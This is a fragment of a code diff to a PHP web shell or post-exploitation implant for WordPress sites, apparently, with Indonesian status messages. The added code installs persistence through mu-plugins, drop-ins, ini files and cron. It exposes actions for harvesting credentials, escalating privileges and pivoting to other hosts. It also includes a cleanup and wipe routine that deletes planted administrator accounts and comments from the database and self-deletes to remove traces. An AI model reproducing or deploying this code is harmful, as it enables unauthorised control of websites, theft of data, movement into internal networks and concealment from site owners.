+        if ($cfg !== '' && @is_file($cfg . '.bbhx-bak')) {
+            $rr = bbhx_s_wpconfig_restore();
+            $add('wpconfig', !empty($rr['ok']), $cfg . (empty($rr['ok']) ? ' (' . ($rr['error'] ?? '') . ')' : ' (dipulihkan dari .bbhx-bak)'));
+        }
+        list($m, $err) = bbhx_s_db();
+        if ($m) {
+            $info = bbhx_s_info();
+            $prefix = (string) (($info['table_prefix'] ?? '') !== '' ? $info['table_prefix'] : 'wp_');
+            $pt = '`' . str_replace('`', '``', $prefix);
+            $ids = [];
+            $q = @$m->query("SELECT ID, user_login FROM {$pt}users` WHERE user_login LIKE 'bbhx\\_%' OR user_login LIKE 'bbhx-ap%' OR user_login LIKE 'wp\\_svc\\_%' OR user_email LIKE '%@bbhx.local'");
+            if ($q) { while ($r = $q->fetch_row()) $ids[] = [(int) $r[0], (string) $r[1]]; $q->free(); }
+            if ($ids) {
+                $idList = implode(',', array_map(function ($x) { return (int) $x[0]; }, $ids));
+                $names = implode(', ', array_map(function ($x) { return $x[1]; }, $ids));
+                $o1 = @$m->query("DELETE FROM {$pt}usermeta` WHERE user_id IN ({$idList})");
+                $o2 = @$m->query("DELETE FROM {$pt}users` WHERE ID IN ({$idList})");
+                $add('users', ($o1 !== false && $o2 !== false), count($ids) . ' user dihapus: ' . $names);
+            } else $add('users', true, 'tidak ada user bbhx_*/wp_svc_*');
+            $cids = [];
+            $cq = @$m->query("SELECT comment_ID FROM {$pt}comments` WHERE comment_author LIKE 'bbhx%' OR comment_author_email LIKE '%bbhx%'");
+            if ($cq) { while ($r = $cq->fetch_row()) $cids[] = (int) $r[0]; $cq->free(); }
+            if ($cids) {
+                $cl = implode(',', $cids);
+                $o1 = @$m->query("DELETE FROM {$pt}commentmeta` WHERE comment_id IN ({$cl})");
+                $o2 = @$m->query("DELETE FROM {$pt}comments` WHERE comment_ID IN ({$cl})");
+                $add('comments', ($o1 !== false && $o2 !== false), count($cids) . ' komentar bbhx* dihapus');
+            } else $add('comments', true, 'tidak ada komentar bbhx*');
+            $m->close();
+        } else {
+            $add('db', true, 'dilewati: ' . (string) $err, true);
+        }
+        foreach (array_filter(array_map('trim', explode(',', (string) $extra))) as $xf) {
+            $xp = bbhx_s_abs($xf);
+            if (@file_exists($xp)) $add('file', @unlink($xp), $xp);
+        }
+        $res = ['ok' => true, 'wipe' => (bool) $wipe, 'items' => $items, 'self_deleted' => null];
+        if ($wipe) {
+            $sd = @unlink(BBHX_SELF);
+            $res['self_deleted'] = (bool) $sd;
+            $res['self'] = BBHX_SELF;
+            $items[] = ['what' => 'self', 'ok' => (bool) $sd, 'skipped' => false, 'detail' => BBHX_SELF];
+            $res['items'] = $items;
+        }
+        $failed = 0;
+        foreach ($items as $it) if (empty($it['ok']) && empty($it['skipped'])) $failed++;
+        $res['failed'] = $failed;
+        $res['ok'] = ($failed === 0);
+        return $res;
     }
 
     $raw = isset($_GET['bbhx']) && !is_array($_GET['bbhx']) ? (string) $_GET['bbhx'] : '';
@@ -1100,17 +1605,23 @@ HTML;
     }
     if ($act === 'persist') {
         $f = bbhx_s_p('f');
-        if ($f === '') {
-            $base = defined('ABSPATH') ? rtrim(ABSPATH, '/\\') : rtrim((string) ($_SERVER['DOCUMENT_ROOT'] ?? ''), '/\\');
-            if ($base === '') $base = dirname(BBHX_SELF);
-            $f = $base . '/wp-content/mu-plugins/bbhx-persist.php';
-        }
-        $f = bbhx_s_abs($f);
-        $dir = dirname($f);
-        if (!@is_dir($dir)) @mkdir($dir, 0755, true);
-        $data = @file_get_contents(BBHX_SELF);
-        $ok = ($data !== false) && (@file_put_contents($f, $data) !== false);
-        bbhx_s_json($ok ? ['ok' => true, 'path' => $f, 'url' => bbhx_s_url($f), 'bytes' => strlen((string) $data)] : ['ok' => false, 'error' => 'gagal persist ke ' . $f], $ok ? 200 : 500);
+        $m = bbhx_s_p('m');
+        if ($m === '') $m = ($f !== '') ? 'mu' : 'mu,dropin,ini,cron';
+        $r = bbhx_s_persist_full($m, $f);
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 500);
+    }
+    if ($act === 'harvest') bbhx_s_json(bbhx_s_harvest());
+    if ($act === 'privesc') bbhx_s_json(bbhx_s_privesc());
+    if ($act === 'pivot') {
+        $toMs = (int) bbhx_s_p('to', '300');
+        if ($toMs <= 0) $toMs = 300;
+        $r = bbhx_s_pivot(bbhx_s_p('h'), bbhx_s_p('p'), $toMs / 1000.0, bbhx_s_p('meta', '1') !== '0');
+        bbhx_s_json($r);
+    }
+    if ($act === 'cleanup' || $act === 'wipe') {
+        if (bbhx_s_p('confirm') !== '1') bbhx_s_json(['ok' => false, 'error' => 'tambah &confirm=1 buat ' . $act], 400);
+        $r = bbhx_s_cleanup($act === 'wipe', bbhx_s_p('x'));
+        bbhx_s_json($r, !empty($r['ok']) ? 200 : 500);
     }
     if ($act === 'selfdestruct') {
         if (bbhx_s_p('confirm') !== '1') bbhx_s_json(['ok' => false, 'error' => 'tambah &confirm=1 buat hapus file ini'], 400);
